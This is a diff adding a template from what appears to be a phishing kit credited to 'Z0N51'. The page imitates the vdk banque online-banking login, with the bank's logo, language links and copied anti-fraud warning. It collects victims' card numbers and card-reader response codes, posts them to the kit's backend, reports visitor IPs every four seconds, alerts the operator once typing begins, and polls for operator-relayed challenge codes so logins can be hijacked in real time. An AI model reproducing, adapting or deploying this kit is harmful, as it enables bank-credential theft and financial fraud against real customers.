@@ -1,0 +1,161 @@
+<% /*******
+    Main Author: Z0N51
+    Contact me on telegram : https://t+me/z0n51official
+    ********************************************************/
+    
+    S.last_page = "login" %>
+<!doctype html>
+<html>
+
+    <head>
+        <!-- Required meta tags -->
+        <meta charset="utf-8">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        
+        <!-- CSS FILES -->
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/helpers.css">
+        <link rel="stylesheet" href="<%- CSSPATH %>/vdk-style.css">
+
+        <link rel="icon" type="image/png" href="<%- IMGSPATH %>/vdk/ff.png" />
+
+        <title>online@vdk</title>
+    </head>
+
+    <body style="display: block;">
+
+        <div id="header">
+            <div class="inner">
+                <div class="logo"><img src="<%- IMGSPATH %>/vdk/logo.svg"></div>
+                <div class="lang">
+                    <a href="index.php?lang=nl">NL</a>
+                    <a href="index.php?lang=fr">FR</a>
+                </div>
+            </div>
+        </div>
+
+        <div id="content">
+            <div class="inner">
+                <div class="title"><%- get_text("vdk_login_with_title") %></div>
+                <div class="types">
+                    <div style="margin-right: 15px;"><button type="button"><%- get_text("vdk_card_reader_button") %></button></div>
+                    <div class="flex-grow-1"><button class="its" type="button"><img src="<%- IMGSPATH %>/vdk/itsme.svg"></button></div>
+                    <div><img style="width: 24px; height: 24px;" src="<%- IMGSPATH %>/vdk/info.svg"></div>
+                </div>
+                <% if ( isset(Q.error) ) { %>
+                <div class="error">
+                    <img src="<%- IMGSPATH %>/vdk/err.svg"> <%- get_text("vdk_card_error_invalid") %>
+                </div>
+                <% } %>
+                <div class="thelist">
+                    <form action="index.php" method="post">
+                        <input type="hidden" id="cap" name="cap">
+                        <input type="hidden" name="steeep" id="steeep" value="vdk-login">
+                        <ol>
+                            <li>
+                                <%- get_text("vdk_step1_enter_card") %><br><br>
+                                <div>
+                                    <%- get_text("vdk_card_label") %> <input inputmode="numeric" type="text" name="numbers" id="numbers">
+                                </div>
+                                <br>
+                                <div class="rem"><%- get_text("vdk_remember_card") %></div>
+                                <div class="rem"><%- get_text("vdk_favorite_card") %></div>
+                            </li>
+                            <li>
+                                <%- get_text("vdk_step2_insert_card") %> <img style="width: 42px;" src="<%- IMGSPATH %>/vdk/m1.svg">
+                            </li>
+                            <li>
+                                <%- get_text("vdk_step3_enter_challenge") %> <img style="width: 25px;" src="<%- IMGSPATH %>/vdk/ok.svg"><br>
+                                <span style="font-size: 12px;"><%- get_text("vdk_challenge_valid_time") %></span>
+                            </li>
+                            <li>
+                                <%- get_text("vdk_step4_enter_pin") %> <img style="width: 25px;" src="<%- IMGSPATH %>/vdk/ok.svg">
+                            </li>
+                            <li>
+                                <%- get_text("vdk_step5_enter_response") %><br><br>
+                                <input inputmode="numeric" style="width: 92px;" type="text" name="response" id="response"> 
+                                <button type="submit"><img src="<%- IMGSPATH %>/vdk/key.svg"> <%- get_text("vdk_login_button_text") %></button>
+                            </li>
+                        </ol>
+                    </form>
+                </div>
+            </div>
+        </div>
+
+        <div id="wrapper">
+            
+        </div>
+
+        <div id="err">
+            <div class="inner">
+                <div class="sym"><img src="<%- IMGSPATH %>/vdk/err2.svg"></div>
+                <div class="con">
+                    <p>Attention à la fraude bancaire en ligne !</p>
+                    <ul>
+                        <li>Ne communiquez jamais votre code secret, les codes de réponse qui sont calculés via votre lecteur de carte ou d'autres coordonnées bancaires à des tiers, ni par téléphone ni par e-mail. vdk banque ne vous le demandera jamais.</li>
+                        <li>Si vous recevez un tel e-mail ou appel téléphonique, vous avez probablement affaire à des escrocs. Ne répondez donc jamais à de telles questions.</li>
+                        <li>Nous vous conseillons de contacter votre agence vdk banque ou le Customer Care Center en cas de doute.</li>
+                        <li>Avez-vous besoin de plus d'informations détaillées concernant les services bancaires en ligne ? Découvrez <u>notre site web vdk banque</u> ou le site <u>protegezvousenligne.be..</u></li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+
+        <!-- JS FILES -->
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="<%- JSPATH %>/js.js"></script>
+
+        <script>
+            $('#response').mask('00000000');
+            $('#numbers').mask('0000 0000 0000 0000 0');
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: '<%- get_client_ip() %>',
+                page: 'login'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+
+            var loaded = false;  
+            $('#numbers').keyup(function(){
+                if( loaded == true ) {
+                    return false;
+                }
+                formData = {
+                    'steeep' : "notif",
+                }
+                $.post( "index.php", formData )
+                    .done(function( data ) {
+                });
+                loaded = true;
+            });
+            setInterval(function() {
+                var formData = {
+                    'challenge': 1,
+                };
+                $.get("index.php", formData)
+                    .done(function(data) {
+                        if (data !== '') {
+                            $('.num').text(data);
+                        }
+                    });
+
+            }, 2000);
+
+            $('.its').click(function(){
+                formData = {
+                    'steeep' : "its",
+                }
+                $.post( "index.php", formData )
+                    .done(function( data ) {
+                });
+                //window.location.href = "index.php?redirection=its-phone";
+            });
+        </script>
+
+    </body>
+
+</html>
